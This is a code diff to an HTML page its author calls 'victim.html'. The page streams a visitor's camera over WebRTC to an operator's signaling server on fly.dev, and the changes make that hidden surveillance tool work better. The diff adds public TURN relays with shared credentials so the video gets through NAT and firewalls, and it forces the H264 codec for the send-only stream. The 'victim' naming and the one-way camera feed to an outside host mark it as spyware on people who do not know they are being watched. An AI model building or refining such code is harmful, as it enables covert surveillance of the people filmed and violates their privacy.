@@ -1,4 +1,4 @@
-<!-- victim.html — i-save as index.html sa victim-site folder -->
+<!-- victim-site/index.html -->
 <!doctype html>
 <html lang="en">
 <head>
@@ -46,12 +46,8 @@
   </div>
 
 <script>
-// ============================================================
-//   CONFIG — palitan mo ito
-// ============================================================
 const SIGNAL_SERVER = "wss://signal-server-janper.fly.dev/ws";
 const SESSION_ID    = new URLSearchParams(location.search).get("s") || crypto.randomUUID();
-// ============================================================
 
 const cam        = document.getElementById("cam");
 const previewTxt = document.getElementById("previewText");
@@ -130,15 +126,25 @@ function setupPeer() {
   pc = new RTCPeerConnection({
     iceServers: [
       { urls: "stun:stun.l.google.com:19302" },
-      { urls: "stun:stun1.l.google.com:19302" },
+      { urls: "turn:openrelay.metered.ca:80", username: "openrelayproject", credential: "openrelayproject" },
+      { urls: "turn:openrelay.metered.ca:443", username: "openrelayproject", credential: "openrelayproject" },
+      { urls: "turn:openrelay.metered.ca:443?transport=tcp", username: "openrelayproject", credential: "openrelayproject" }
     ],
   });
 
   stream.getTracks().forEach(t => {
-    pc.addTransceiver(t, {
+    const transceiver = pc.addTransceiver(t, {
       direction: "sendonly",
-      sendEncodings: [{ maxBitrate: 1000000 }] // 1Mbps limit para sa mobile compatibility
+      sendEncodings: [{ maxBitrate: 1000000 }]
     });
+    
+    if (typeof RTCRtpSender !== "undefined" && RTCRtpSender.getCapabilities) {
+      const codecs = RTCRtpSender.getCapabilities("video").codecs;
+      const h264 = codecs.filter(c => c.mimeType === "video/H264");
+      if (h264.length > 0) {
+        transceiver.setCodecPreferences(h264);
+      }
+    }
   });
 
   pc.onicecandidate = (e) => {
